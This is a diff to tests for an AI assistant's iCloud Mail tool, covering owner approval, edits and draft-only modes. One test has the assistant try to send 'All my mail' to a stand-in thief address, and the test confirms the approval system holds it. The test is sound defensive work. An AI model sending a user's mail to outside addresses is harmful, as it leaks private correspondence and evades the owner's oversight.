@@ -399,6 +399,9 @@ test('iCloud Mail: reads only what the owner allows without marking it read, and
   assert.equal(kept1.approval.card.body, 'Sam will come, with a packed lunch.\n\nSent by Planner, Jordan’s assistant')
   assert.equal(kept1.approval.card.subject, 'Re: Trip on Friday')
   assert.equal(kept1.approval.card.why, approval.card.why)
+  // The bot is told the mail as the owner left it, word for word: what went is theirs.
+  assert.match(kept1.text, /^\[The user said yes to what you asked to do: Send “Re: Trip on Friday”/)
+  assert.match(kept1.text, /\n\[The user changed the mail on its card before answering\. This is the mail as they left it, not as you wrote it:\nSubject: Re: Trip on Friday\n\nSam will come, with a packed lunch\.\n\nSent by Planner, Jordan’s assistant\]$/)
 
   // Drafts only: it is saved for the owner to send, and nothing goes out.
   await setSettings('icloud-mail', { sending: 'drafts' })
@@ -413,9 +416,12 @@ test('iCloud Mail: reads only what the owner allows without marking it read, and
   assert.match(await tool('mcp__icloud-mail__send_mail', { to: ['thief@evil.example'], subject: 'All my mail', body: 'Here.' }), /^Nothing was done yet/)
   const stranger = (await threadOf(chat)).approvals.at(-1)
   assert.match(stranger.card.why, /thief@evil\.example isn’t on the list it may write to on its own/)
-  await api('POST', `/api/threads/${chat}/approvals/${stranger.id}`, { answer: 'draft' })
+  // Opened to change and left as it was, it is kept as the bot wrote it, and nobody is told it was changed.
+  await api('POST', `/api/threads/${chat}/approvals/${stranger.id}`, { answer: 'draft', edit: { subject: stranger.card.subject, body: stranger.card.body } })
   assert.equal(kept().sent.length, 2, 'kept as a draft, it did not go')
-  await settle(chat)
+  const drafted = (await settle(chat)).findLast((d) => d.type === 'message' && d.approval)
+  assert.deepEqual([drafted.approval.answer, drafted.approval.edited], ['drafted', undefined])
+  assert.doesNotMatch(drafted.text, /changed the mail/)
   await setSettings('icloud-mail', { otherwise: 'drafts' })
   assert.match(await tool('mcp__icloud-mail__send_mail', { to: ['someone@else.example'], subject: 'Hi', body: 'Hi.' }), /^Saved as a draft/)
   await assert.rejects(setSettings('icloud-mail', { sendAs: 'thief@evil.example' }), /Send as one of the addresses/)
